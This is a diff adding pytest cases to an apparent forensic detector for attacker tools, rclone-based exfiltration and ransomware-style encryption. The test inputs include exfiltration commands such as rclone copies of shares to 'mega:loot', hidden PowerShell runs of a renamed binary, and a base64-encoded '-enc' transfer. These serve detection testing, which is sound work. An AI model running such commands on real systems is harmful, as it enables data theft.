@@ -1,6 +1,7 @@
 """v2.9: the attacker toolkit, staging and exfiltration, encryption on disk, and the work order.
 Each rule is shown to fire, to hold back on the ordinary lookalike, and to say what it could not see."""
 
+import base64
 import json
 import re
 from pathlib import Path
@@ -70,6 +71,19 @@ class TestToolkit:
         plain = Evidence(events=[run("robocopy copy d:\\data e:\\x", "robocopy.exe"), run("notepad rclone.txt", "notepad.exe")])
         assert attacker_toolkit(plain)["count"] == 0
 
+    def test_a_run_belongs_to_the_file_that_ran(self):
+        named = [{"path": "D:\\old\\rclone.exe", "name": "rclone.exe", "size": 1, "created": ""}]
+        ev = Evidence(events=[run("C:\\tools\\rclone.exe version", "rclone.exe")], file_scan=scan(named=named))
+        state = {i["path"].lower(): i["state"] for i in attacker_toolkit(ev)["items"]}
+        assert state["d:\\old\\rclone.exe"] == "present" and state["c:\\tools\\rclone.exe"] == "run"
+
+    @pytest.mark.parametrize("name, product", [("UnRAR.exe", "winrar"), ("7z2408-x64.exe", "7-zip"),
+                                               ("RcloneBrowser.exe", "rclone browser"), ("WinSCP-6.3.5-Setup.exe", "winscp")])
+    def test_a_file_still_named_after_its_product_is_not_renamed(self, name, product):
+        ev = Evidence(amcache=[{"kind": "file", "name": name, "path": f"c:\\x\\{name}", "sha1": "", "recorded": "",
+                                "publisher": "", "product": product, "signed": "", "key": "k"}])
+        assert not any("renamed" in " ".join(i["notes"]) for i in attacker_toolkit(ev)["items"])
+
     def test_quiet_says_when_the_disk_was_not_scanned(self):
         assert "was not collected" in attacker_toolkit(Evidence())["note"]
 
@@ -109,6 +123,31 @@ class TestExfiltration:
         r = staging_exfiltration(self.ev(cmd))
         assert len(r["leads"]) == 1 and not r["findings"] and "another name" not in r["leads"][0]["caveat"]
 
+    def test_an_encoded_transfer_is_read_decoded(self):
+        blob = base64.b64encode("rclone.exe copy C:\\d store:x".encode("utf-16-le")).decode()
+        assert staging_exfiltration(self.ev(f"powershell -enc {blob}"))["leads"][0]["remote"] == "store"
+
+    @pytest.mark.parametrize("cmd", ['"C:\\Program Files\\B\\rclone-amd64.exe" sync D:\\b store:bk --config c.conf',
+                                     "powershell -File C:\\scripts\\backup.ps1 sync D:\\data store:bucket --config x.conf"])
+    def test_a_versioned_name_or_a_script_is_not_a_false_name(self, cmd):
+        assert [i["level"] for i in staging_exfiltration(self.ev(cmd))["items"]] == ["lead"]
+
+    def test_two_remotes_of_one_name_are_told_apart_or_said_to_be_unclear(self):
+        def cfg(path, kind, host=""):
+            return {"tool": "rclone", "kind": "config", "path": path, "remotes": [
+                {"name": "remote", "settings": {"type": kind, "host": host}, "secrets_present": []}]}
+        tools = [cfg("c:\\a\\rclone.conf", "mega"), cfg("c:\\b\\rclone.conf", "sftp", "10.0.0.5")]
+        plain = Evidence(events=[run("c:\\x\\a.exe copy d:\\f remote:in --transfers 8")], transfer_tools=tools)
+        assert "several settings files" in staging_exfiltration(plain)["findings"][0]["statement"]
+        named = Evidence(events=[run("c:\\x\\a.exe copy d:\\f remote:in --config c:\\a\\rclone.conf")], transfer_tools=tools)
+        assert "MEGA" in staging_exfiltration(named)["findings"][0]["statement"]
+
+    def test_a_server_by_bare_name_is_inside(self):
+        tools = [{"tool": "rclone", "kind": "config", "path": "c", "remotes": [
+            {"name": "nas", "settings": {"type": "sftp", "host": "nas01"}, "secrets_present": []}]}]
+        ev = Evidence(events=[run("C:\\ProgramData\\J\\a.exe copy D:\\f nas:in --transfers 8")], transfer_tools=tools)
+        assert not staging_exfiltration(ev)["findings"] and staging_exfiltration(ev)["leads"]
+
     def test_a_nightly_backup_is_two_leads(self):
         r = staging_exfiltration(self.ev(run(self.PACK, ts="2026-05-02T09:00:00Z"),
                                          "C:\\ProgramData\\chocolatey\\bin\\rclone.exe copy D:\\bk store:co"))
@@ -119,6 +158,12 @@ class TestExfiltration:
         ("cmd /c rclone move C:\\Data store:x", ("c:\\data", "store")),
         ("rclone copy C:\\Data :mega,user=a,pass=b:x", ("c:\\data", ":mega")),
         ("a.exe --config c.conf copy \\\\fs\\hr store:x", ("\\\\fs\\hr", "store")),
+        ("powershell -c \"& C:\\Users\\Public\\svch.exe copy C:\\Shares mega:loot --transfers 8\"", ("c:\\shares", "mega")),
+        ("powershell -w hidden -c rclone.exe copy C:\\d mega:x", ("c:\\d", "mega")),
+        ('cmd /c "cd /d C:\\t && rclone.exe copy C:\\d mega:x"', ("c:\\d", "mega")),
+        ('cmd /c start "job" /min rclone.exe copy C:\\d mega:x', ("c:\\d", "mega")),
+        ("rclone copy --max-depth 2 C:\\d mega:x", ("c:\\d", "mega")), ("rclone --contimeout 60s copy C:\\d mega:x -P", ("c:\\d", "mega")),
+        ("tar -cf a.tar x; echo copy a b:c", None), ("cmd /c", None), ("powershell -file", None),
         ("rclone copy store:x C:\\Data", None), ("rclone copy a:x b:y", None), ("rclone copy C:\\a D:\\b", None),
         ("s3cmd sync D:\\ s3://b --config=x", None), ("robocopy D:\\a E:\\b", None), ("git copy x y:z", None), ("", None)])
     def test_what_counts_as_a_copy_out(self, cmd, want):
@@ -208,6 +253,8 @@ class TestEncryption:
             assert encryption_activity(ev)["leads"] and not encryption_activity(ev)["findings"]
         sparse = {**self.NOTE, "folders": 8}                              # beside a few of the folders only
         assert not encryption_activity(Evidence(file_scan=scan(appended_extensions=[self.ext()], repeated_files=[sparse])))["findings"]
+        nightly = self.ext(minutes=[{"minute": f"2026-0{1 + i // 28}-{1 + i % 28:02d}T01:00Z", "count": 3} for i in range(150)])
+        assert encryption_activity(Evidence(file_scan=scan(appended_extensions=[nightly], repeated_files=[self.NOTE])))["count"] == 0
         few = self.ext(count=20, folders=3)
         assert encryption_activity(Evidence(file_scan=scan(appended_extensions=[few], repeated_files=[self.NOTE])))["count"] == 0
 
